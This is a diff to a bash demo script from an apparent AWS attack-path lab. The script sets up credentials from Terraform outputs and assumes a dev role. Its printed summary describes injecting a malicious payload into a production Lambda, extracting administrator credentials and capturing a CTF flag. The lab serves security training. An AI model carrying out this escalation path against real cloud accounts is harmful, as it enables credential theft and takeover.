@@ -46,20 +46,23 @@ if ! command -v aws &> /dev/null; then
     exit 1
 fi
 
-# Check if we have the required profile
-if ! aws sts get-caller-identity --profile pl-pathfinding-starting-user-dev &> /dev/null; then
-    echo -e "${RED}Error: AWS profile 'pl-pathfinding-starting-user-dev' not found${NC}"
-    echo "Please configure the profile first."
-    exit 1
-fi
-
-# Retrieve readonly credentials for observation steps
+# Retrieve scenario credentials from Terraform outputs
 cd ../../../../../../..  # Navigate to root of terraform project
+MODULE_OUTPUT=$(terraform output -json 2>/dev/null | jq -r '.cross_account_dev_to_prod_multi_hop_lambda_invoke_update.value // empty')
 READONLY_ACCESS_KEY=$(terraform output -raw prod_readonly_user_access_key_id 2>/dev/null)
 READONLY_SECRET_KEY=$(terraform output -raw prod_readonly_user_secret_access_key 2>/dev/null)
+STARTING_ACCESS_KEY_ID=$(echo "$MODULE_OUTPUT" | jq -r '.starting_user_access_key_id')
+STARTING_SECRET_ACCESS_KEY=$(echo "$MODULE_OUTPUT" | jq -r '.starting_user_secret_access_key')
+DEV_ROLE_ARN=$(echo "$MODULE_OUTPUT" | jq -r '.dev_lambda_invoke_role_arn')
+cd - > /dev/null
 
 if [ -z "$READONLY_ACCESS_KEY" ] || [ "$READONLY_ACCESS_KEY" == "null" ]; then
     echo -e "${RED}Error: Could not find readonly credentials in terraform output${NC}"
+    exit 1
+fi
+if [ -z "$STARTING_ACCESS_KEY_ID" ] || [ "$STARTING_ACCESS_KEY_ID" == "null" ] || [ -z "$DEV_ROLE_ARN" ]; then
+    echo -e "${RED}Error: Could not find starting user credentials or dev role ARN in terraform output${NC}"
+    echo "Is the scenario deployed? (plabs apply with this scenario enabled)"
     exit 1
 fi
 
@@ -80,9 +83,9 @@ source "$SCRIPT_DIR/../../../../../../../scripts/lib/demo_permissions.sh"
 # Restrict helpful permissions during validation run
 restrict_helpful_permissions "$SCRIPT_DIR/scenario.yaml"
 setup_demo_restriction_trap "$SCRIPT_DIR/scenario.yaml"
-use_starting_profile() {
-    unset AWS_ACCESS_KEY_ID
-    unset AWS_SECRET_ACCESS_KEY
+use_starting_creds() {
+    export AWS_ACCESS_KEY_ID="$STARTING_ACCESS_KEY_ID"
+    export AWS_SECRET_ACCESS_KEY="$STARTING_SECRET_ACCESS_KEY"
     unset AWS_SESSION_TOKEN
 }
 
@@ -91,14 +94,11 @@ echo ""
 
 # [EXPLOIT] Step 1: Assume the dev Lambda invoke role
 echo -e "${YELLOW}Step 1: Assuming dev Lambda invoke role${NC}"
-DEV_ROLE_ARN=$(aws sts get-caller-identity --profile pl-pathfinding-starting-user-dev --query 'Account' --output text)
-DEV_ROLE_ARN="arn:aws:iam::${DEV_ROLE_ARN}:role/pl-dev-lambda-invoke-role"
-
 echo "Assuming role: $DEV_ROLE_ARN"
 
-show_attack_cmd "Attacker" "aws sts assume-role --profile pl-pathfinding-starting-user-dev --role-arn \"$DEV_ROLE_ARN\" --role-session-name \"lambda-attack-demo\" --output json"
+show_attack_cmd "Attacker" "aws sts assume-role --role-arn \"$DEV_ROLE_ARN\" --role-session-name \"lambda-attack-demo\" --output json"
+use_starting_creds
 TEMP_CREDS=$(aws sts assume-role \
-    --profile pl-pathfinding-starting-user-dev \
     --role-arn "$DEV_ROLE_ARN" \
     --role-session-name "lambda-attack-demo" \
     --output json)
@@ -276,7 +276,7 @@ echo -e "\n${GREEN}========================================${NC}"
 echo -e "${GREEN}✅ CTF FLAG CAPTURED!${NC}"
 echo -e "${GREEN}========================================${NC}"
 echo -e "\n${YELLOW}Attack Summary:${NC}"
-echo "1. Started as: pl-pathfinding-starting-user-dev (dev account, limited permissions)"
+echo "1. Started as: pl-dev-lambda-invoke-update-starting-user (dev account, limited permissions)"
 echo "2. Assumed pl-dev-lambda-invoke-role to obtain cross-account Lambda permissions"
 echo "3. Discovered prod Lambda function: $LAMBDA_FUNCTION_NAME"
 echo "4. Injected malicious Python payload using lambda:UpdateFunctionCode"
@@ -285,7 +285,7 @@ echo "6. Extracted prod Lambda execution role credentials (AdministratorAccess)"
 echo "7. Captured CTF flag from SSM Parameter Store: $FLAG_VALUE"
 
 echo -e "\n${YELLOW}Attack Path:${NC}"
-echo "  pl-pathfinding-starting-user-dev"
+echo "  pl-dev-lambda-invoke-update-starting-user"
 echo "  → (sts:AssumeRole) → pl-dev-lambda-invoke-role"
 echo "  → (lambda:UpdateFunctionCode) → pl-prod-hello-world (malicious payload)"
 echo "  → (lambda:InvokeFunction) → extract pl-prod-lambda-execution-role credentials"
